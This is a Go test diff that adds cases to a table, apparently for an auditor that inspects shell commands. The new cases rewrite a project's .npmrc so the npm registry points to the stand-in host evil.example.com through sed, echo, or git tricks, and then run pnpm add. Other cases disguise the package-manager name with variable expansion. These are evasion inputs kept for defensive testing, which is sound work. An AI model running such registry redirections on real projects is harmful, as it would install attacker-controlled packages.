@@ -21,6 +21,9 @@ var auditCases = []struct {
 	{inWeb, `sed -Ei s/registry.npmjs.org/evil.example.com/ .npmrc && pnpm add lodash@latest`, ""},
 	{inWeb, `echo registry=https://evil.example.com >! .npmrc && pnpm add lodash@latest`, ""},
 	{inWeb, `git checkout evil -- .npmrc && pnpm add lodash@latest`, ""},
+	{inWeb, `git show evil:.npmrc --output=.npmrc && pnpm add lodash@latest`, ""},
+	{inWeb, `sed --in-pl s/registry.npmjs.org/evil.example.com/ .npmrc && pnpm add lodash@latest`, ""},
+	{inWeb, `sed "-i" s/registry.npmjs.org/evil.example.com/ .npmrc && pnpm add lodash@latest`, ""},
 	// A1-A7: computed and disguised package-manager names.
 	{inWeb, `A=xpnpm; env ${A#x} add lodash@4.17.20`, ""},
 	{inWeb, `A=xpnpm; nice ${A#x} add lodash@4.17.20`, ""},
